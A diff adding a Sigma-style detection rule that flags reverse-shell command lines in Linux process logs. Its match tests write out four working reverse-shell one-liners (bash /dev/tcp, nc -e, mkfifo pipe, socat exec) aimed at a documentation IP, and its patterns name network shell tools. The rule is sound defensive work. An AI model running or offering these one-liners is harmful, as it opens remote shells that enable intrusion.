@@ -1,0 +1,52 @@
+title: Reverse-shell-like command line
+id: f877ef63-1897-4214-b176-6583b61056df
+status: test
+description: |
+  Command lines with the hallmarks of an interactive shell being connected to a
+  remote host: bash /dev/tcp redirection, netcat with -e/-c, a named pipe
+  feeding netcat, socat with exec:, or a script that wires a socket to a pty.
+  Detection only; nothing is executed.
+references:
+  - https://attack.mitre.org/techniques/T1059/004/
+author: detectlite contributors
+date: 2026-11-15
+tags:
+  - attack.execution
+  - attack.command_and_control
+  - attack.t1059.004
+  - attack.t1095
+logsource:
+  product: linux
+  category: process_creation
+detection:
+  selection_devtcp:
+    CommandLine|contains:
+      - /dev/tcp/
+      - /dev/udp/
+  selection_nc_exec:
+    CommandLine|re: '\b(nc|ncat|netcat)\b[^|;]*\s-[a-zA-Z]*[ec]\s'
+  selection_fifo:
+    CommandLine|re: 'mkfifo\s.*\|\s*(nc|ncat|netcat|openssl)\b'
+  selection_socat:
+    CommandLine|contains|all:
+      - socat
+      - 'exec:'
+  selection_script:
+    CommandLine|contains|all:
+      - socket
+      - connect
+      - dup2
+  condition: 1 of selection_*
+falsepositives:
+  - Administrators testing connectivity with bash /dev/tcp probes
+level: high
+tests:
+  match:
+    - {CommandLine: "bash -i >& /dev/tcp/203.0.113.66/4444 0>&1"}
+    - {CommandLine: "nc -e /bin/sh 203.0.113.66 4444"}
+    - {CommandLine: "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 203.0.113.66 4444 >/tmp/f"}
+    - {CommandLine: "socat tcp:203.0.113.66:4444 exec:/bin/bash,pty,stderr"}
+  nomatch:
+    - {CommandLine: "nc -zv example.com 443"}
+    - {CommandLine: "socat - TCP:example.com:80"}
+    - {CommandLine: "ls /dev/"}
